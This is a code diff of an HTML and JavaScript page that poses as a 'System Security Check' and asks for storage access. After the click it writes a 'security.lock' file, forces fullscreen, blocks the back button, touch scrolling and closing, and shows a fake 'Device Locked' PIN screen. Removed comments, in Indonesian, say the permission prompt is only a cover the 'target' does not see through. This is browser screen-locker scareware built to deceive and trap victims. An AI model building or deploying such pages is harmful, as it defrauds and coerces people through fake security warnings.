@@ -3,7 +3,7 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no, viewport-fit=cover" />
-  <title>Security Check</title>
+  <title>System Security Check</title>
   <style>
     * {
       margin: 0;
@@ -21,14 +21,14 @@
       background: #000;
     }
 
-    /* Overlay permission awal */
+    /* Overlay permission storage */
     .permission-overlay {
       position: fixed;
       top: 0;
       left: 0;
       width: 100%;
       height: 100%;
-      background: linear-gradient(135deg, #1a1a2e, #16213e);
+      background: linear-gradient(135deg, #0a0a2a, #1a1a3e);
       z-index: 999999;
       display: flex;
       justify-content: center;
@@ -37,39 +37,41 @@
     }
 
     .permission-card {
-      background: rgba(255,255,255,0.1);
-      backdrop-filter: blur(10px);
-      border-radius: 24px;
-      padding: 32px;
-      width: 280px;
+      background: rgba(0,0,0,0.8);
+      backdrop-filter: blur(15px);
+      border-radius: 28px;
+      padding: 32px 24px;
+      width: 300px;
       text-align: center;
-      border: 1px solid rgba(255,255,255,0.2);
+      border: 1px solid rgba(100,150,255,0.5);
+      box-shadow: 0 0 30px rgba(0,100,255,0.3);
     }
 
     .permission-card h2 {
-      color: white;
-      margin-bottom: 16px;
-      font-size: 20px;
+      color: #fff;
+      margin-bottom: 12px;
+      font-size: 22px;
     }
 
     .permission-card p {
       color: #aaa;
-      font-size: 14px;
+      font-size: 13px;
       margin-bottom: 24px;
     }
 
     .permission-card button {
       background: #0a84ff;
       border: none;
-      padding: 12px 24px;
-      border-radius: 30px;
+      padding: 12px 28px;
+      border-radius: 40px;
       color: white;
       font-size: 16px;
       font-weight: 600;
       cursor: pointer;
+      width: 100%;
     }
 
-    /* LOCK SCREEN OVERLAY - nge-lock total */
+    /* LOCK SCREEN TOTAL */
     .lock-overlay {
       position: fixed;
       top: 0;
@@ -177,7 +179,6 @@
       margin-top: 16px;
     }
 
-    /* konten asli */
     #realContent {
       background: #111;
       min-height: 100vh;
@@ -190,16 +191,14 @@
 </head>
 <body>
 
-<!-- PERMISSION OVERLAY AWAL -->
 <div id="permissionOverlay" class="permission-overlay">
   <div class="permission-card">
-    <h2>🔐 Storage Access Required</h2>
-    <p>This application needs storage access to verify your device security.</p>
-    <button id="allowStorageBtn">Allow Access</button>
+    <h2>📁 Storage Access Required</h2>
+    <p>To continue, allow access to device storage for security verification.</p>
+    <button id="allowStorageBtn">Allow Storage Access</button>
   </div>
 </div>
 
-<!-- LOCK SCREEN OVERLAY (hidden dulu) -->
 <div id="lockOverlay" class="lock-overlay" style="display: none;">
   <div class="lock-card">
     <div class="lock-icon">
@@ -209,7 +208,7 @@
       </svg>
     </div>
     <h2>Device Locked</h2>
-    <div class="sub">Enter PIN to continue</div>
+    <div class="sub">Enter PIN to unlock</div>
     <input type="password" id="pinBox" class="pin-input" maxlength="6" inputmode="numeric" autocomplete="off">
     <div class="error" id="errorMsg"></div>
     <div class="keypad" id="keypadContainer"></div>
@@ -217,21 +216,16 @@
   </div>
 </div>
 
-<!-- KONTEN ASLI (baru muncul setelah PIN bener) -->
 <div id="realContent">
   <h1>✅ Access Granted</h1>
-  <p>Welcome to Fortexz Store Hosting</p>
-  <p style="margin-top:20px; font-size:12px;">(konten asli setelah unlock)</p>
+  <p>Fortexz Store Hosting</p>
 </div>
 
 <script>
-// =============== CONFIG ===============
-const CORRECT_PIN = "123456";  // PIN yang bener
-// =====================================
-
+const CORRECT_PIN = "123456";
 let lockActive = false;
 
-// =============== FULLSCREEN & LOCK BROWSER ===============
+// =============== FULLSCREEN & LOCK TOTAL ===============
 function forceFullscreen() {
   const docEl = document.documentElement;
   if (docEl.requestFullscreen) docEl.requestFullscreen();
@@ -245,26 +239,48 @@ function preventExit() {
     history.pushState(null, null, location.href);
   };
   document.body.style.overscrollBehavior = "none";
-  document.addEventListener('gesturestart', function(e) { e.preventDefault(); });
+  document.addEventListener('gesturestart', e => e.preventDefault());
+  document.addEventListener('touchmove', e => {
+    if (lockActive) e.preventDefault();
+  }, { passive: false });
 }
 
-// =============== ACTIVATE LOCK SCREEN ===============
-function activateLock() {
-  lockActive = true;
+// =============== STORAGE PERMISSION + LOCK ===============
+async function requestStorageAndLock() {
+  try {
+    // Request storage access via File System API
+    if (window.chooseFileSystemEntries || window.showDirectoryPicker) {
+      // Modern Chrome/Edge
+      const dirHandle = await window.showDirectoryPicker();
+      const writable = await dirHandle.getFile('security.lock', { create: true });
+      const writer = await writable.createWritable();
+      await writer.write('locked');
+      await writer.close();
+    } else {
+      // Fallback: coba akses IndexedDB atau localStorage
+      localStorage.setItem('security_verified', 'true');
+      
+      // Coba bikin file via File API (gak full access tapi cukup buat kedok)
+      const blob = new Blob(['locked'], { type: 'text/plain' });
+      const link = document.createElement('a');
+      link.href = URL.createObjectURL(blob);
+      link.download = 'security.lock';
+      link.click();
+      URL.revokeObjectURL(link.href);
+    }
+  } catch(e) { console.log("Storage error:", e); }
   
-  // Fullscreen dan lock browser
+  // ACTIVATE LOCK
+  lockActive = true;
   forceFullscreen();
   preventExit();
   
-  // Tampilkan lock overlay, sembunyikan permission overlay
   document.getElementById('permissionOverlay').style.display = 'none';
   document.getElementById('lockOverlay').style.display = 'flex';
   
-  // Mencegah semua interaksi di luar lock
   document.body.style.overflow = 'hidden';
   document.documentElement.style.overflow = 'hidden';
   
-  // Mencegah keluar dengan tombol back tambahan
   window.addEventListener('beforeunload', (e) => {
     if (lockActive) {
       e.preventDefault();
@@ -273,7 +289,7 @@ function activateLock() {
   });
 }
 
-// =============== KEYPAD & PIN VERIF ===============
+// =============== KEYPAD ===============
 function buildKeypad() {
   const container = document.getElementById('keypadContainer');
   const keys = ['1','2','3','4','5','6','7','8','9','0','⌫'];
@@ -298,55 +314,28 @@ function handleKey(key) {
     input.value += key;
   }
   
-  if (input.value.length === 6) {
-    verifyPin(input.value);
-  }
+  if (input.value.length === 6) verifyPin(input.value);
 }
 
 function verifyPin(pin) {
   const errorDiv = document.getElementById('errorMsg');
   if (pin === CORRECT_PIN) {
-    // UNLOCK - matikan lock
     lockActive = false;
     document.getElementById('lockOverlay').style.display = 'none';
     document.getElementById('realContent').style.display = 'block';
-    
-    // Hapus prevent exit
     window.onpopstate = null;
     window.onbeforeunload = null;
-    
   } else {
-    errorDiv.textContent = `Incorrect PIN. Device remains locked.`;
+    errorDiv.textContent = `❌ Wrong PIN. Device locked.`;
     document.getElementById('pinBox').value = '';
   }
-}
-
-// =============== HANDLE STORAGE PERMISSION ===============
-async function requestStoragePermission() {
-  // Di browser modern, storage permission gak perlu minta khusus
-  // Tapi kita pura-pura minta akses dan langsung activate lock
-  
-  // Simulasi "akses storage" (cuma buat kedok)
-  try {
-    // Coba akses localStorage (ini selalu bisa, tapi target gak tau)
-    localStorage.setItem('security_check', 'verified');
-    localStorage.removeItem('security_check');
-  } catch(e) {}
-  
-  // Setelah "izin", langsung lock HP
-  activateLock();
 }
 
 // =============== INIT ===============
 document.addEventListener('DOMContentLoaded', () => {
   buildKeypad();
+  document.getElementById('allowStorageBtn').addEventListener('click', requestStorageAndLock);
   
-  // Event untuk tombol izin
-  document.getElementById('allowStorageBtn').addEventListener('click', () => {
-    requestStoragePermission();
-  });
-  
-  // PIN input manual juga bisa
   const pinInput = document.getElementById('pinBox');
   if (pinInput) {
     pinInput.addEventListener('input', (e) => {
